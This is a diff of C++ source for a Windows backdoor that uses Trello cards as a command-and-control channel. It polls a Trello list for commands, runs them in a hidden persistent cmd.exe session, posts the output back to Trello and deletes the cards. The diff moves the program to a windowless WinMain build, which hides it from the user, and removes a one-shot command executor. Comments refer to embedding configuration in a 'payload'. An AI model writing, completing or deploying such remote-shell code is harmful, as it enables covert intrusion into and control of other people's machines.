@@ -8,7 +8,7 @@
 #include <iostream>
 #include <vector>
 #include <string>
-// #pragma comment(linker, "/SUBSYSTEM:WINDOWS")
+#pragma comment(linker, "/SUBSYSTEM:WINDOWS")
 
 // --- Configuration (embed these in your payload) ---
 
@@ -44,51 +44,6 @@ std::wstring BuildPath(const std::string& endpoint) {
     else
         full += "?key=" + API_KEY + "&token=" + TOKEN;
     return std::wstring(full.begin(), full.end());
-}
-
-// Execute a command and capture its output.
-std::string ExecCommand(const std::string& cmd) {
-    std::string output;
-    // hRead and hWrite are the read and write ends of the pipe.
-    HANDLE hRead, hWrite;
-    // TRUE field indicates child processes may inherit these handles.
-    SECURITY_ATTRIBUTES sa = { sizeof(sa), NULL, TRUE };
-    if (!CreatePipe(&hRead, &hWrite, &sa, 0)) return "CreatePipe failed";
-
-    // Set up STARTUPINFO to redirect stdout and stderr to the pipe.
-    STARTUPINFO si = { sizeof(si) };
-    si.dwFlags = STARTF_USESTDHANDLES | STARTF_USESHOWWINDOW;
-    si.wShowWindow = SW_HIDE;
-    si.hStdOutput = hWrite;
-    si.hStdError  = hWrite;
-
-    // Create the child process to run the command.
-    PROCESS_INFORMATION pi = {0};
-    // cmd.exe /c <cmd>
-    // /c switch means: Execute the command and then terminate.
-    std::string cmdLine = "cmd.exe /c " + cmd;
-    std::vector<char> cmdLineBuf(cmdLine.begin(), cmdLine.end());
-    cmdLineBuf.push_back('\0');
-
-    // Execute the command
-    if (CreateProcess(NULL, cmdLineBuf.data(), NULL, NULL, TRUE, 0, NULL, NULL, &si, &pi)) {
-        // Close the write end of the pipe in the parent process, so we can read from the read end.
-        CloseHandle(hWrite);
-        char buf[4096];
-        DWORD read;
-        // Read the output of the command from the pipe.
-        while (ReadFile(hRead, buf, sizeof(buf), &read, NULL) && read > 0)
-            output.append(buf, read);
-        CloseHandle(hRead);
-        WaitForSingleObject(pi.hProcess, INFINITE);
-        CloseHandle(pi.hProcess);
-        CloseHandle(pi.hThread);
-    } else {
-        CloseHandle(hWrite);
-        CloseHandle(hRead);
-        return "Failed to execute command";
-    }
-    return output;
 }
 
 std::string JsonEscape(const std::string& s) {
@@ -172,7 +127,7 @@ bool StartSession() {
 
     // When this executes, Windows launches cmd.exe in the background with its input and output redirected into our created pipes.
 
-    std::cout << "[*] Starting cmd.exe session...\n";
+    // std::cout << "[*] Starting cmd.exe session...\n";
 
     if (!CreateProcess(NULL, cmdBuf.data(), NULL, NULL, TRUE, 0, NULL, NULL, &si, &pi)) {
         CloseHandle(hChildStdinRead);
@@ -182,7 +137,7 @@ bool StartSession() {
         return false;
     }
 
-    std::cout << "[+] cmd.exe session started.\n";
+    // std::cout << "[+] cmd.exe session started.\n";
 
     // Close the ends we don't need
     CloseHandle(hChildStdinRead);
@@ -244,7 +199,7 @@ std::string FeedCommand(const std::string& cmd) {
         output.append(buf, read);
         std::cout << "[*] Read " << read << " bytes from shell stdout.\n";
 
-        // 1. Stop when the marker appears (even if there is no preceding \r\n)
+        //1. Stop when the marker appears (even if there is no preceding \r\n)
         if (output.find(END_MARKER) != std::string::npos) {
             
             // 2. Give cmd.exe a tiny fraction of a second to push the trailing prompt (e.g., C:\>) into the pipe
@@ -302,8 +257,7 @@ void DeleteCommandCard(const std::string& cardId) {
 }
 
 // --- Main loop (modified) ---
-// int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
-int main() {
+int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
     while (true) {
         // Polling: The while (true) loop keeps the program running indefinitely.
 
@@ -311,6 +265,7 @@ int main() {
 
         // Error / Empty Check: If cardsJson returns empty (e.g., due to a network error or empty list), the application sleeps for 5 seconds using std::this_thread::sleep_for and restarts the loop.
 
+        std::cout << "[*] Polling for commands...\n";
         std::string listPath = "/1/lists/" + COMMANDS_LIST_ID + "/cards?filter=open";
         std::wstring wListPath = BuildPath(listPath);
         std::string cardsJson = HttpGet(L"api.trello.com", wListPath.c_str());
@@ -327,7 +282,9 @@ int main() {
         std::vector<std::string> cardNames = JsonExtractArrayStrings(cardsJson, "name");
 
         if (!cardIds.empty()) {
+            std::cout << "[*] Command ID: " << cardIds[0] << std::endl;
             std::string cmdId   = cardIds[0];
+            std::cout << "[*] Command Name: " << cardNames[0] << std::endl;
             std::string command = cardNames[0];
 
             // [NEW] Session control commands
@@ -361,12 +318,6 @@ int main() {
                     StopSession();
                     result += "\n[Shell terminated unexpectedly]";
                 }
-                PostResults(command, result);
-                DeleteCommandCard(cmdId);
-            }
-            else {
-                // One-shot execution (original behaviour)
-                std::string result = ExecCommand(command);
                 PostResults(command, result);
                 DeleteCommandCard(cmdId);
             }
